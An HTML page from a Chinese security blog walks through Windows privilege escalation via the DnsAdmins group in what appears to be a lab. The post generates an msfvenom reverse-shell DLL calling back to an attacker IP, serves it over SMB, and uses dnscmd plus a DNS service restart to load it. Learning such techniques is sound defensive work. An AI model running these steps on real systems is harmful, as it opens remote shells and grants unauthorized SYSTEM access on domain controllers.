@@ -1,0 +1,429 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+<meta name="viewport" content="width=device-width">
+<meta name="theme-color" content="#f6f7f4" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#080b0a" media="(prefers-color-scheme: dark)"><meta name="generator" content="Hexo 7.3.0">
+
+  <link rel="apple-touch-icon" sizes="180x180" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="32x32" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="16x16" href="/images/favicon.svg">
+  <link rel="mask-icon" href="/images/favicon.svg" color="#f6f7f4">
+
+<link rel="stylesheet" href="/css/main.css">
+
+
+
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/7.0.0/css/all.min.css" integrity="sha256-VHqXKFhhMxcpubYf9xiWdCiojEbY9NexQ4jh8AxbvcM=" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.css" integrity="sha256-mdaMxrItEW6hMIVJJNPKuX0B7KCSJQVEv3mVY4N2we4=" crossorigin="anonymous">
+
+<script class="next-config" data-name="main" type="application/json">{"hostname":"owefsad.github.io","root":"/","images":"/images","scheme":"Gemini","darkmode":true,"version":"8.29.0","exturl":false,"sidebar":{"position":"right","width_expanded":320,"width_dual_column":260,"display":"post","padding":18,"offset":12},"hljswrap":true,"codeblock":{"theme":{"light":"stackoverflow-dark","dark":"stackoverflow-dark"},"prism":{"light":"prism","dark":"prism-dark"},"copy_button":{"enable":true,"style":"flat"},"fold":{"enable":false,"height":500},"language":true},"bookmark":{"enable":false,"color":"#222","save":"auto"},"mediumzoom":false,"lazyload":false,"pangu":false,"comments":{"style":"tabs","active":"utterances","storage":true,"lazyload":false,"nav":null,"activeClass":"utterances"},"stickytabs":false,"motion":{"enable":false,"async":false,"duration":200,"transition":{"menu_item":"fadeInDown","post_block":"fadeIn","post_header":"fadeInDown","post_body":"fadeInDown","coll_header":"fadeInLeft","sidebar":"fadeInUp"}},"i18n":{"placeholder":"搜索...","empty":"没有找到任何搜索结果：${query}","hits_time":"找到 ${hits} 个搜索结果（用时 ${time} 毫秒）","hits":"找到 ${hits} 个搜索结果"}}</script><script src="/js/config.js" defer></script>
+
+    <meta name="description" content="简介 通过DnsAdmins用户组可写入恶意dll，重启dns服务器即可执行恶意dll。">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Windows Privilege Escalate: DnsAdmins Group">
+<meta property="og:url" content="https://owefsad.github.io/windows-privilege-escalate-DnsAdmins-Group.html">
+<meta property="og:site_name" content="owefsad">
+<meta property="og:description" content="简介 通过DnsAdmins用户组可写入恶意dll，重启dns服务器即可执行恶意dll。">
+<meta property="og:locale" content="zh_CN">
+<meta property="article:published_time" content="2020-06-06T21:53:41.000Z">
+<meta property="article:modified_time" content="2026-09-21T15:10:33.006Z">
+<meta property="article:author" content="owefsad">
+<meta property="article:tag" content="Windows">
+<meta property="article:tag" content="DnsAdmins">
+<meta name="twitter:card" content="summary">
+
+
+<link rel="canonical" href="https://owefsad.github.io/windows-privilege-escalate-DnsAdmins-Group.html">
+
+
+<script class="next-config" data-name="page" type="application/json">{"sidebar":"","isHome":false,"isPost":true,"lang":"zh-CN","comments":true,"permalink":"https://owefsad.github.io/windows-privilege-escalate-DnsAdmins-Group.html","path":"windows-privilege-escalate-DnsAdmins-Group.html","title":"Windows Privilege Escalate: DnsAdmins Group"}</script>
+
+<script class="next-config" data-name="calendar" type="application/json">""</script>
+<title>Windows Privilege Escalate: DnsAdmins Group | owefsad</title>
+  
+
+  <script src="/js/third-party/analytics/baidu-analytics.js" defer></script>
+  <script async src="https://hm.baidu.com/hm.js?2a72b138b6ef81ae123fcd18e91fa843"></script>
+
+
+
+
+
+
+
+  
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.umd.js" integrity="sha256-QnJV4HT5r8i89ovZGRD86iynZqHerEbT2xt69vDM36I=" crossorigin="anonymous" defer></script>
+<script src="/js/utils.js" defer></script><script src="/js/sidebar.js" defer></script><script src="/js/next-boot.js" defer></script>
+
+  
+
+
+
+  <script src="/js/third-party/fancybox.js" defer></script>
+
+
+
+  
+
+
+
+
+<script class="theme-init">
+  (function () {
+    try {
+      var mode = localStorage.getItem('site-theme');
+      if (!mode) {
+        mode = window.matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light';
+      }
+      document.documentElement.setAttribute('data-theme', mode);
+      document.documentElement.style.colorScheme = mode;
+    } catch (e) {}
+  })();
+</script>
+
+  <noscript>
+    <link rel="stylesheet" href="/css/noscript.css">
+  </noscript>
+</head>
+
+<body itemscope itemtype="http://schema.org/WebPage">
+  <div class="headband"></div>
+
+  <main class="main">
+    <div class="column">
+      <header class="header" itemscope itemtype="http://schema.org/WPHeader"><div class="site-brand-container">
+  <div class="site-nav-toggle">
+    <div class="toggle" aria-label="切换导航栏" role="button">
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+    </div>
+  </div>
+
+  <div class="site-meta">
+
+    <a href="/" class="brand" rel="start">
+      <i class="logo-line"></i>
+      <p class="site-title">owefsad</p>
+      <i class="logo-line"></i>
+    </a>
+      <p class="site-subtitle" itemprop="description">应用安全研究笔记</p>
+  </div>
+
+  <div class="site-nav-right">
+    <div class="toggle popup-trigger" aria-label="搜索" role="button">
+    </div>
+  </div>
+</div>
+
+
+
+<nav class="site-nav">
+  <ul class="main-menu menu"><li class="menu-item menu-item-home"><a href="/" rel="section">首页</a></li><li class="menu-item menu-item-archives"><a href="/archives/" rel="section">归档</a></li><li class="menu-item menu-item-categories"><a href="/categories/" rel="section">分类</a></li><li class="menu-item menu-item-tags"><a href="/tags/" rel="section">标签</a></li><li class="menu-item menu-item-about"><a href="/resume/" rel="section">关于</a></li>
+  </ul>
+</nav>
+
+
+
+
+</header>
+        
+  
+  <aside class="sidebar">
+
+    <div class="sidebar-inner sidebar-nav-active sidebar-toc-active">
+      <ul class="sidebar-nav">
+        <li class="sidebar-nav-toc">
+          文章目录
+        </li>
+        <li class="sidebar-nav-overview">
+          站点概览
+        </li>
+      </ul>
+
+      <div class="sidebar-panel-container">
+        <!--noindex-->
+        <div class="post-toc-wrap sidebar-panel">
+            <div class="post-toc animated"><ol class="nav"><li class="nav-item nav-level-4"><a class="nav-link" href="#%E6%BC%8F%E6%B4%9E%E4%BA%A7%E7%94%9F%E7%9A%84%E5%8E%9F%E5%9B%A0"><span class="nav-number">1.</span> <span class="nav-text">漏洞产生的原因</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E6%9F%A5%E7%9C%8B%E7%94%A8%E6%88%B7%E6%89%80%E5%9C%A8%E7%9A%84%E7%94%A8%E6%88%B7%E7%BB%84"><span class="nav-number">2.</span> <span class="nav-text">查看用户所在的用户组</span></a><ol class="nav-child"><li class="nav-item nav-level-5"><a class="nav-link" href="#net-user"><span class="nav-number">2.1.</span> <span class="nav-text">net user</span></a></li><li class="nav-item nav-level-5"><a class="nav-link" href="#whomi-groups"><span class="nav-number">2.2.</span> <span class="nav-text">whomi &#x2F;groups</span></a></li></ol></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E7%94%9F%E6%88%90%E6%81%B6%E6%84%8FDLL%E6%96%87%E4%BB%B6"><span class="nav-number">3.</span> <span class="nav-text">生成恶意DLL文件</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E4%BC%A0%E8%BE%93dll%E6%96%87%E4%BB%B6%E5%88%B0%E5%8F%97%E5%AE%B3%E8%80%85%E6%9C%BA%E5%99%A8"><span class="nav-number">4.</span> <span class="nav-text">传输dll文件到受害者机器</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E6%B3%A8%E5%85%A5dll%E6%96%87%E4%BB%B6%E6%8F%90%E6%9D%83"><span class="nav-number">5.</span> <span class="nav-text">注入dll文件提权</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#dnscmd"><span class="nav-number">6.</span> <span class="nav-text">dnscmd</span></a></li></ol></div>
+        </div>
+        <!--/noindex-->
+
+        <div class="site-overview-wrap sidebar-panel">
+          <div class="site-author animated" itemprop="author" itemscope itemtype="http://schema.org/Person">
+    <img class="site-author-image" itemprop="image" alt="owefsad"
+      src="/uploads/avatar.svg">
+  <p class="site-author-name" itemprop="name">owefsad</p>
+  <div class="site-description" itemprop="description">分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具</div>
+</div>
+<div class="site-state-wrap animated">
+  <nav class="site-state">
+      <div class="site-state-item site-state-posts">
+        <a href="/archives/">
+          <span class="site-state-item-count">94</span>
+          <span class="site-state-item-name">日志</span>
+        </a>
+      </div>
+      <div class="site-state-item site-state-categories">
+          <a href="/categories/">
+        <span class="site-state-item-count">7</span>
+        <span class="site-state-item-name">分类</span></a>
+      </div>
+      <div class="site-state-item site-state-tags">
+          <a href="/tags/">
+        <span class="site-state-item-count">177</span>
+        <span class="site-state-item-name">标签</span></a>
+      </div>
+  </nav>
+</div>
+  <div class="links-of-author animated">
+      <span class="links-of-author-item">
+        <a href="https://github.com/owefsad" title="GitHub → https:&#x2F;&#x2F;github.com&#x2F;owefsad" rel="noopener me" target="_blank"><i class="fab fa-github fa-fw"></i>GitHub</a>
+      </span>
+      <span class="links-of-author-item">
+        <a href="mailto:1547147759@gmail.com" title="E-Mail → mailto:1547147759@gmail.com" rel="noopener me" target="_blank"><i class="fa fa-envelope fa-fw"></i>E-Mail</a>
+      </span>
+  </div>
+
+        </div>
+      </div>
+    </div>
+
+    
+  </aside>
+
+
+    </div>
+
+    <div class="main-inner post posts-expand">
+
+
+  
+
+
+<div class="post-block">
+  
+  
+
+  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="zh-CN">
+    <link itemprop="mainEntityOfPage" href="https://owefsad.github.io/windows-privilege-escalate-DnsAdmins-Group.html">
+
+    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
+      <meta itemprop="image" content="/uploads/avatar.svg">
+      <meta itemprop="name" content="owefsad">
+    </span>
+
+    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
+      <meta itemprop="name" content="owefsad">
+      <meta itemprop="description" content="分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具">
+    </span>
+
+    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
+      <meta itemprop="name" content="Windows Privilege Escalate: DnsAdmins Group | owefsad">
+      <meta itemprop="description" content="">
+    </span>
+      <header class="post-header">
+        <h1 class="post-title" itemprop="name headline">
+          Windows Privilege Escalate: DnsAdmins Group
+        </h1>
+
+        <div class="post-meta-container">
+          <div class="post-meta">
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-calendar"></i>
+      </span>
+      <span class="post-meta-item-text">发表于</span>
+
+      <time title="创建时间：2020-06-07 05:53:41" itemprop="dateCreated datePublished" datetime="2020-06-07T05:53:41+08:00">2020-06-07</time>
+    </span>
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-folder"></i>
+      </span>
+      <span class="post-meta-item-text">分类于</span>
+        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
+          <a href="/categories/%E5%AE%89%E5%85%A8%E7%A0%94%E7%A9%B6/" itemprop="url" rel="index"><span itemprop="name">安全研究</span></a>
+        </span>
+    </span>
+
+  
+</div>
+
+        </div>
+      </header>
+
+    
+    
+    
+    <div class="post-body" itemprop="articleBody"><p>简介</p>
+<p>通过DnsAdmins用户组可写入恶意dll，重启dns服务器即可执行恶意dll。</p>
+<span id="more"></span>
+
+
+
+<h4 id="漏洞产生的原因"><a href="#漏洞产生的原因" class="headerlink" title="漏洞产生的原因"></a>漏洞产生的原因</h4><p>DnsAdmins用户组<a target="_blank" rel="noopener" href="https://docs.microsoft.com/en-us/windows/security/identity-protection/access-control/active-directory-security-groups#dnsadmins">官方介绍</a>，</p>
+<h4 id="查看用户所在的用户组"><a href="#查看用户所在的用户组" class="headerlink" title="查看用户所在的用户组"></a>查看用户所在的用户组</h4><ul>
+<li>1.输入<code>net user &lt;usernaame&gt; /domain</code>，查看 </li>
+<li>2.输入<code>whoami /groups</code>查看</li>
+</ul>
+<h5 id="net-user"><a href="#net-user" class="headerlink" title="net user"></a>net user</h5><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br></pre></td><td class="code"><pre><span class="line">$ net user yran /domain</span><br><span class="line">User name                    ryan</span><br><span class="line">Full Name                    Ryan Bertrand</span><br><span class="line">Comment</span><br><span class="line">User<span class="string">&#x27;s comment</span></span><br><span class="line"><span class="string">Country/region code          000 (System Default)</span></span><br><span class="line"><span class="string">Account active               Yes</span></span><br><span class="line"><span class="string">Account expires              Never</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string">Password last set            6/6/2020 3:08:02 PM</span></span><br><span class="line"><span class="string">Password expires             Never</span></span><br><span class="line"><span class="string">Password changeable          6/7/2020 3:08:02 PM</span></span><br><span class="line"><span class="string">Password required            Yes</span></span><br><span class="line"><span class="string">User may change password     Yes</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string">Workstations allowed         All</span></span><br><span class="line"><span class="string">Logon script</span></span><br><span class="line"><span class="string">User profile</span></span><br><span class="line"><span class="string">Home directory</span></span><br><span class="line"><span class="string">Last logon                   6/5/2020 10:16:17 AM</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string">Logon hours allowed          All</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string">Local Group Memberships</span></span><br><span class="line"><span class="string">Global Group memberships     *Domain Users         *Contractors</span></span><br><span class="line"><span class="string">The command completed successfully.</span></span><br></pre></td></tr></table></figure>
+
+<p>用户所在的组为：Domain Users、Contractors</p>
+<h5 id="whomi-groups"><a href="#whomi-groups" class="headerlink" title="whomi &#x2F;groups"></a>whomi &#x2F;groups</h5><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br></pre></td><td class="code"><pre><span class="line">*Evil-WinRM* PS C:\Users\ryan\Documents&gt; <span class="built_in">whoami</span> /groups</span><br><span class="line"></span><br><span class="line">GROUP INFORMATION</span><br><span class="line">-----------------</span><br><span class="line"></span><br><span class="line">Group Name                                 Type             SID                                            Attributes</span><br><span class="line">========================================== ================ ============================================== ===============================================================</span><br><span class="line">Everyone                                   Well-known group S-1-1-0                                        Mandatory group, Enabled by default, Enabled group</span><br><span class="line">BUILTIN\Users                              Alias            S-1-5-32-545                                   Mandatory group, Enabled by default, Enabled group</span><br><span class="line">BUILTIN\Pre-Windows 2000 Compatible Access Alias            S-1-5-32-554                                   Mandatory group, Enabled by default, Enabled group</span><br><span class="line">BUILTIN\Remote Management Users            Alias            S-1-5-32-580                                   Mandatory group, Enabled by default, Enabled group</span><br><span class="line">NT AUTHORITY\NETWORK                       Well-known group S-1-5-2                                        Mandatory group, Enabled by default, Enabled group</span><br><span class="line">NT AUTHORITY\Authenticated Users           Well-known group S-1-5-11                                       Mandatory group, Enabled by default, Enabled group</span><br><span class="line">NT AUTHORITY\This Organization             Well-known group S-1-5-15                                       Mandatory group, Enabled by default, Enabled group</span><br><span class="line">MEGABANK\Contractors                       Group            S-1-5-21-1392959593-3013219662-3596683436-1103 Mandatory group, Enabled by default, Enabled group</span><br><span class="line">MEGABANK\DnsAdmins                         Alias            S-1-5-21-1392959593-3013219662-3596683436-1101 Mandatory group, Enabled by default, Enabled group, Local Group</span><br><span class="line">NT AUTHORITY\NTLM Authentication           Well-known group S-1-5-64-10                                    Mandatory group, Enabled by default, Enabled group</span><br><span class="line">Mandatory Label\Medium Mandatory Level     Label            S-1-16-8192</span><br></pre></td></tr></table></figure>
+
+<p>用户所在的组：Everyone、Users、Pre-Windows 2000 Compatible Access、Remote Management Users、NETWORK、Authenticated Users、This Organization、Contractors、DnsAdmins、NTLM Authentication</p>
+<p>从两条命令的输出发现，域用户组的数量不一致，<code>net user</code>可以查看到全局用户组<code>Domain   Users</code>，但未查询到本地用户组<code>DnsAdmins</code></p>
+<!--为什么会出现这种情况 ？
+
+两者有何区别？原理是什么？-->
+
+
+
+
+
+<h4 id="生成恶意DLL文件"><a href="#生成恶意DLL文件" class="headerlink" title="生成恶意DLL文件"></a>生成恶意DLL文件</h4><figure class="highlight routeros"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ msfvenom -a x64 -p windows/x64/shell_reverse_tcp <span class="attribute">LHOST</span>=192.168.43.100 <span class="attribute">LPORT</span>=4444 -f dll &gt; privesc.dll</span><br></pre></td></tr></table></figure>
+
+
+
+<h4 id="传输dll文件到受害者机器"><a href="#传输dll文件到受害者机器" class="headerlink" title="传输dll文件到受害者机器"></a>传输dll文件到受害者机器</h4><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ <span class="built_in">sudo</span> python smbserver.py &lt;shareName&gt; &lt;path/of/share&gt;</span><br></pre></td></tr></table></figure>
+
+<p>启动smb服务后，在本地使用smbclient尝试访问smb服务，查看是否可以成功访问</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ smbclient -L &lt;target ip&gt; --no-pass </span><br></pre></td></tr></table></figure>
+
+
+
+<h4 id="注入dll文件提权"><a href="#注入dll文件提权" class="headerlink" title="注入dll文件提权"></a>注入dll文件提权</h4><p>修改配置</p>
+<p>查看主机名<code>hostname</code></p>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$</span> dnscmd &lt;FQDN of DC or servername&gt; /config /serverlevelplugindll \\UNC_path</span><br><span class="line">eg:</span><br><span class="line"><span class="variable">$</span> dnscmd testmachine.test.local /config /serverlevelplugindll \\<span class="number">192.168</span>.<span class="number">43.100</span>\share\privesc.dll</span><br></pre></td></tr></table></figure>
+
+<p>检查配置是否写入成功</p>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">PS</span> C:\&gt; <span class="built_in">Get-ItemProperty</span></span><br><span class="line">HKLM:\SYSTEM\CurrentControlSet\Services\DNS\Parameters\ <span class="literal">-Name</span> ServerLevelPluginDll</span><br></pre></td></tr></table></figure>
+
+
+
+<p>重启dns服务</p>
+<p>sc.exe后跟的servername需要加<code>\\</code>前缀</p>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$</span> sc.exe &lt;FQDN of DC&gt; stop dns</span><br><span class="line"><span class="variable">$</span> sc.exe &lt;FQDN of DC&gt; <span class="built_in">start</span> dns</span><br></pre></td></tr></table></figure>
+
+
+
+<h4 id="dnscmd"><a href="#dnscmd" class="headerlink" title="dnscmd"></a>dnscmd</h4><figure class="highlight pgsql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br><span class="line">78</span><br><span class="line">79</span><br><span class="line">80</span><br><span class="line">81</span><br><span class="line">82</span><br><span class="line">83</span><br></pre></td><td class="code"><pre><span class="line">*Evil-WinRM* PS C:\Users\ryan\Documents&gt; dnscmd</span><br><span class="line"></span><br><span class="line"><span class="keyword">Usage</span>: DnsCmd &lt;ServerName&gt; &lt;Command&gt; [&lt;Command Parameters&gt;]</span><br><span class="line"></span><br><span class="line">&lt;ServerName&gt;:</span><br><span class="line">  IP address <span class="keyword">or</span> host <span class="type">name</span>    <span class="comment">-- remote or local DNS server</span></span><br><span class="line">  .                          <span class="comment">-- DNS server on local machine</span></span><br><span class="line">&lt;Command&gt;:</span><br><span class="line">  /<span class="keyword">Info</span>                      <span class="comment">-- Get server information</span></span><br><span class="line">  /Config                    <span class="comment">-- Reset server or zone configuration</span></span><br><span class="line">  /EnumZones                 <span class="comment">-- Enumerate zones</span></span><br><span class="line">  /<span class="keyword">Statistics</span>                <span class="comment">-- Query/clear server statistics data</span></span><br><span class="line">  /ClearCache                <span class="comment">-- Clear DNS server cache</span></span><br><span class="line">  /WriteBackFiles            <span class="comment">-- Write back all zone or root-hint datafile(s)</span></span><br><span class="line">  /StartScavenging           <span class="comment">-- Initiates server scavenging</span></span><br><span class="line">  /IpValidate                <span class="comment">-- Validate remote DNS servers</span></span><br><span class="line">  /EnumKSPs                  <span class="comment">-- Enumerate available key storage providers</span></span><br><span class="line">  /ResetListenAddresses      <span class="comment">-- Set server IP address(es) to serve DNS requests</span></span><br><span class="line">  /ResetForwarders           <span class="comment">-- Set DNS servers to forward recursive queries to</span></span><br><span class="line">  /ZoneInfo                  <span class="comment">-- View zone information</span></span><br><span class="line">  /ZoneAdd                   <span class="comment">-- Create a new zone on the DNS server</span></span><br><span class="line">  /ZoneDelete                <span class="comment">-- Delete a zone from DNS server or DS</span></span><br><span class="line">  /ZonePause                 <span class="comment">-- Pause a zone</span></span><br><span class="line">  /ZoneResume                <span class="comment">-- Resume a zone</span></span><br><span class="line">  /ZoneReload                <span class="comment">-- Reload zone from its database (file or DS)</span></span><br><span class="line">  /ZoneWriteBack             <span class="comment">-- Write back zone to file</span></span><br><span class="line">  /ZoneRefresh               <span class="comment">-- Force refresh of secondary zone from master</span></span><br><span class="line">  /ZoneUpdateFromDs          <span class="comment">-- Update a DS integrated zone by data from DS</span></span><br><span class="line">  /ZonePrint                 <span class="comment">-- Display all records in the zone</span></span><br><span class="line">  /ZoneResetType             <span class="comment">-- Change zone type</span></span><br><span class="line">  /ZoneResetSecondaries      <span class="comment">-- Reset secondary\notify information for a zone</span></span><br><span class="line">  /ZoneResetScavengeServers  <span class="comment">-- Reset scavenging servers for a zone</span></span><br><span class="line">  /ZoneResetMasters          <span class="comment">-- Reset secondary zone&#x27;s master servers</span></span><br><span class="line">  /ZoneExport                <span class="comment">-- Export a zone to file</span></span><br><span class="line">  /ZoneChangeDirectoryPartition <span class="comment">-- Move a zone to another directory partition</span></span><br><span class="line">  /ZoneSeizeKeymasterRole    <span class="comment">-- Seize the key master role for a zone</span></span><br><span class="line">  /ZoneTransferKeymasterRole <span class="comment">-- Transfer the key master role for a zone</span></span><br><span class="line">  /ZoneEnumSKDs              <span class="comment">-- Enumerate the signing key descriptors for a zone</span></span><br><span class="line">  /ZoneAddSKD                <span class="comment">-- Create a new signing key descriptor for a zone</span></span><br><span class="line">  /ZoneDeleteSKD             <span class="comment">-- Delete a signing key descriptor for a zone</span></span><br><span class="line">  /ZoneModifySKD             <span class="comment">-- Modify a signing key descriptor for a zone</span></span><br><span class="line">  /ZoneValidateSigningParameters <span class="comment">-- Validate DNSSEC online signing parameters for a zone</span></span><br><span class="line">  /ZoneSetSKDState           <span class="comment">-- Set Active and/or Standby keys for a signing key descriptor for a zone</span></span><br><span class="line">  /ZoneGetSKDState           <span class="comment">-- Retrieve dynamic state for a signing key descriptor for a zone</span></span><br><span class="line">  /ZonePerformKeyRollover    <span class="comment">-- Trigger a key rollover in a signing key descriptor for a zone</span></span><br><span class="line">  /ZonePokeKeyRollover       <span class="comment">-- Trigger a key rollover in a signing key descriptor for a zone</span></span><br><span class="line">  /ZoneSign                  <span class="comment">-- Signs the zone using DNSSEC online signing parameters</span></span><br><span class="line">  /ZoneUnsign                <span class="comment">-- Removes DNSSEC signatures from a signed zone</span></span><br><span class="line">  /ZoneResign                <span class="comment">-- Regenerate DNSSEC signatures in a signed zone</span></span><br><span class="line">  /EnumRecords               <span class="comment">-- Enumerate records at a name</span></span><br><span class="line">  /RecordAdd                 <span class="comment">-- Create a record in zone or RootHints</span></span><br><span class="line">  /RecordDelete              <span class="comment">-- Delete a record from zone, RootHints or cache</span></span><br><span class="line">  /NodeDelete                <span class="comment">-- Delete all records at a name</span></span><br><span class="line">  /AgeAllRecords             <span class="comment">-- Force aging on node(s) in zone</span></span><br><span class="line">  /TrustAnchorAdd            <span class="comment">-- Create a new trust anchor zone on the DNS server</span></span><br><span class="line">  /TrustAnchorDelete         <span class="comment">-- Delete a trust anchor zone from DNS server or DS</span></span><br><span class="line">  /EnumTrustAnchors          <span class="comment">-- Display status information for trust anchors</span></span><br><span class="line">  /TrustAnchorsResetType     <span class="comment">-- Change zone type for a trust anchor zone</span></span><br><span class="line">  /EnumDirectoryPartitions   <span class="comment">-- Enumerate directory partitions</span></span><br><span class="line">  /DirectoryPartitionInfo    <span class="comment">-- Get info on a directory partition</span></span><br><span class="line">  /CreateDirectoryPartition  <span class="comment">-- Create a directory partition</span></span><br><span class="line">  /DeleteDirectoryPartition  <span class="comment">-- Delete a directory partition</span></span><br><span class="line">  /EnlistDirectoryPartition  <span class="comment">-- Add DNS server to partition replication scope</span></span><br><span class="line">  /UnenlistDirectoryPartition <span class="comment">-- Remove DNS server from replication scope</span></span><br><span class="line">  /CreateBuiltinDirectoryPartitions <span class="comment">-- Create built-in partitions</span></span><br><span class="line">  /ExportSettings            <span class="comment">-- Output settings to DnsSettings.txt in the DNS server database directory</span></span><br><span class="line">  /OfflineSign               <span class="comment">-- Offline signing zone files, including key generation/deletion</span></span><br><span class="line">  /EnumTrustPoints           <span class="comment">-- Display active refresh information for all trust points</span></span><br><span class="line">  /ActiveRefreshAllTrustPoints <span class="comment">-- Perform an active refresh on all trust points now</span></span><br><span class="line">  /RetrieveRootTrustAnchors  <span class="comment">-- Retrieve root trust anchors via HTTPS</span></span><br><span class="line"></span><br><span class="line">&lt;Command Parameters&gt;:</span><br><span class="line">  DnsCmd &lt;CommandName&gt; /? <span class="comment">-- For help info on specific Command</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">In</span> future versions <span class="keyword">of</span> Windows, Microsoft might remove dnscmd.exe.</span><br><span class="line"></span><br><span class="line"><span class="keyword">If</span> you currently use dnscmd.exe <span class="keyword">to</span> configure <span class="keyword">and</span> manage the DNS <span class="keyword">server</span>,</span><br><span class="line">Microsoft recommends that you transition <span class="keyword">to</span> Windows PowerShell.</span><br><span class="line"></span><br><span class="line"><span class="keyword">To</span> <span class="keyword">view</span> a list <span class="keyword">of</span> commands <span class="keyword">for</span> DNS <span class="keyword">server</span> management, <span class="keyword">type</span></span><br><span class="line">&quot;Get-Command -Module DnsServer&quot; at the Windows PowerShell prompt. Additional</span><br><span class="line">information about Windows PowerShell commands <span class="keyword">for</span> DNS <span class="keyword">is</span> available at</span><br><span class="line">http://go.microsoft.com/fwlink/?LinkId=<span class="number">217627.</span></span><br></pre></td></tr></table></figure>
+
+
+
+
+    </div>
+
+    
+    
+    
+
+    <footer class="post-footer">
+          <div class="post-tags">
+              <a href="/tags/Windows/" rel="tag"># Windows</a>
+              <a href="/tags/DnsAdmins/" rel="tag"># DnsAdmins</a>
+          </div>
+
+        
+
+          <div class="post-nav">
+            <div class="post-nav-item">
+                <a href="/HTB-Windows-Nest.html" rel="prev" title="HTB Windows Nest">
+                  <i class="fa fa-angle-left"></i> HTB Windows Nest
+                </a>
+            </div>
